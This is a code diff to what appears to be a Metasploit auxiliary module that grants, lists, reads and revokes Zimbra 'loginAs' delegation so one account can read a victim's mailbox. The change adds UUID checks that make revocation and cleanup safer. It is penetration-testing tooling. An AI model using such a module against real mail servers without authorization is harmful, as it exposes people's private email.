@@ -14,6 +14,10 @@ class MetasploitModule < Msf::Auxiliary
   prepend Msf::Exploit::Remote::AutoCheck
 
   RECOVERY_RECEIPT_ERROR = 'Unable to save the loginAs recovery receipt; no permission change was submitted'
+  EXPECTED_REVOKE_UUIDS = {
+    'EXPECTED_OWNER_UUID' => :victim_uuid,
+    'EXPECTED_GRANTEE_UUID' => :grantee_uuid
+  }.freeze
 
   def initialize(info = {})
     super(
@@ -74,6 +78,8 @@ class MetasploitModule < Msf::Auxiliary
         OptString.new('PASSWORD', [false, 'Grantee password; required by LIST and READ']),
         OptString.new('VICTIM', [true, 'Account that owns the grant and delegated mailbox']),
         OptString.new('VICTIM_PASSWORD', [false, 'Owner password; required by GRANT and REVOKE']),
+        OptString.new('EXPECTED_OWNER_UUID', [false, 'Expected owner UUID from the recovery receipt; set both expected UUIDs'], conditions: ['ACTION', '==', 'REVOKE']),
+        OptString.new('EXPECTED_GRANTEE_UUID', [false, 'Expected grantee UUID from the recovery receipt; set both expected UUIDs'], conditions: ['ACTION', '==', 'REVOKE']),
         OptEnum.new('GRANT_API', [true, 'Grant/revoke handler selection', 'AUTO', %w[AUTO ACCOUNT LEGACY_MAIL]]),
         OptString.new('QUERY', [true, 'Zimbra mailbox query for LIST', 'in:inbox'], conditions: ['ACTION', '==', 'LIST']),
         OptInt.new('MAX_ITEMS', [true, 'Maximum message summaries returned by LIST', 20], conditions: ['ACTION', '==', 'LIST']),
@@ -94,6 +100,11 @@ class MetasploitModule < Msf::Auxiliary
 
     context = owner_action? ? prepare_owner_context : prepare_grantee_context
     return check_code_for_context(context) unless context[:status] == :success
+
+    if action.name == 'REVOKE'
+      reason = revoke_identity_error(context)
+      return Msf::Exploit::CheckCode::Unknown(reason) if reason
+    end
 
     if owner_action?
       permission = permission_state(context)
@@ -150,7 +161,7 @@ class MetasploitModule < Msf::Auxiliary
       fail_with(Failure::BadConfig, "A previous loginAs grant is indeterminate; obtain server-side evidence that the original request finished before using a fresh module instance for recovery. Recovery receipt: #{@created_grant[:receipt]}")
     end
     if @created_grant && action.name != 'REVOKE'
-      fail_with(Failure::BadConfig, "A previous loginAs grant requires explicit recovery before another action can run; inspect the recorded target and account UUIDs, then use a fresh module instance with ACTION REVOKE if removal is intended. Recovery receipt: #{@created_grant[:receipt]}")
+      fail_with(Failure::BadConfig, "A previous loginAs grant requires explicit recovery before another action can run; use a fresh module instance with ACTION REVOKE and both EXPECTED_OWNER_UUID and EXPECTED_GRANTEE_UUID from the receipt if removal is intended. Recovery receipt: #{@created_grant[:receipt]}")
     end
     case action.name
     when 'GRANT'
@@ -204,6 +215,17 @@ class MetasploitModule < Msf::Auxiliary
       return "#{option} is required for this action" if option == required_password && (value.nil? || value.empty?)
       return "#{option} cannot be represented in XML 1.0" if value && !zimbra_xml_string(value)
     end
+
+    if action.name == 'REVOKE'
+      expected = EXPECTED_REVOKE_UUIDS.keys.reject { |option| datastore[option].to_s.empty? }
+      if expected.length == 1
+        return 'EXPECTED_OWNER_UUID and EXPECTED_GRANTEE_UUID must be set together for recovery'
+      end
+
+      expected.each do |option|
+        return "#{option} must be a valid account UUID" unless datastore[option].to_s.match?(ACCOUNT_UUID_PATTERN)
+      end
+    end
     if action.name == 'LIST'
       return 'MAX_ITEMS must be between 1 and 1,000' unless datastore['MAX_ITEMS'].between?(1, 1000)
 
@@ -232,6 +254,9 @@ class MetasploitModule < Msf::Auxiliary
 
     owner = zimbra_get_info(authentication[:token])
     return owner unless owner[:status] == :success
+    unless zimbra_account_uuid?(owner[:id])
+      return owner.merge(status: :malformed, reason: 'GetInfoResponse omitted a valid owner account UUID; no permission operation was attempted')
+    end
 
     report_soap_service(owner[:version])
 
@@ -339,6 +364,8 @@ class MetasploitModule < Msf::Auxiliary
   def run_revoke
     context = prepare_owner_context
     fail_for_context!(context, 'prepare the revocation') unless context[:status] == :success
+    reason = revoke_identity_error(context)
+    fail_with(Failure::BadConfig, reason) if reason
 
     before = permission_state(context)
     fail_for_context!(before, 'read the existing permission state') unless before[:status] == :success
@@ -355,10 +382,38 @@ class MetasploitModule < Msf::Auxiliary
     end
 
     if @created_grant && @created_grant[:target] == cleanup_target &&
-       @created_grant[:context].values_at(:victim_uuid, :grantee_uuid) == context.values_at(:victim_uuid, :grantee_uuid)
+       EXPECTED_REVOKE_UUIDS.values.all? { |key| context[key]&.casecmp?(@created_grant[:context][key]) }
       @created_grant = nil
     end
     print_good("Verified loginAs revocation for #{context[:grantee]} on #{context[:victim]}")
+  end
+
+  # Recovery names may have been reassigned. Pin the resolved identities before
+  # using the owner token and grantee UUID for the permission request.
+  def revoke_identity_error(context)
+    if @created_grant
+      unless @created_grant[:target] == cleanup_target
+        return 'The pending loginAs grant belongs to different target settings; use its recorded target for recovery'
+      end
+
+      recorded = @created_grant[:context] || {}
+      EXPECTED_REVOKE_UUIDS.each_value do |key|
+        unless zimbra_account_uuid?(recorded[key]) && context[key]&.casecmp?(recorded[key])
+          identity = key == :victim_uuid ? 'owner' : 'grantee'
+          return "The resolved account UUID does not match the pending grant's #{identity} UUID; no revocation was attempted"
+        end
+      end
+    end
+
+    EXPECTED_REVOKE_UUIDS.each do |option, key|
+      expected = datastore[option].to_s
+      next if expected.empty?
+
+      unless context[key]&.casecmp?(expected)
+        return "The resolved account UUID does not match #{option}; no revocation was attempted"
+      end
+    end
+    nil
   end
 
   def run_list
@@ -485,7 +540,10 @@ class MetasploitModule < Msf::Auxiliary
       grantee: { name: context[:grantee], id: context[:grantee_uuid] },
       right: 'loginAs', operation: grant ? 'grant' : 'revoke', grant_api: api, revoke_after: datastore['REVOKE_AFTER'],
       preflight: preflight.slice(:allow, :deny),
-      recovery: 'Obtain server-side evidence that the original request finished; an ACL read or elapsed time is insufficient. Then inspect the owner ACL. Use a fresh module instance with ACTION REVOKE and these accounts only if removal is intended. If request completion cannot be established, retain this receipt and treat the outcome as unresolved.'
+      recovery: 'Obtain server-side evidence that the original request finished; an ACL read or elapsed time is insufficient. ' \
+                'Then inspect the owner ACL. If removal is intended, use a fresh module instance with ACTION REVOKE, ' \
+                'set EXPECTED_OWNER_UUID to owner.id and EXPECTED_GRANTEE_UUID to grantee.id from this receipt, and configure these accounts. ' \
+                'If request completion cannot be established, retain this receipt and treat the outcome as unresolved.'
     }
     path = store_loot(
       'zimbra.loginas.recovery', 'application/json', rhost, JSON.pretty_generate(record),
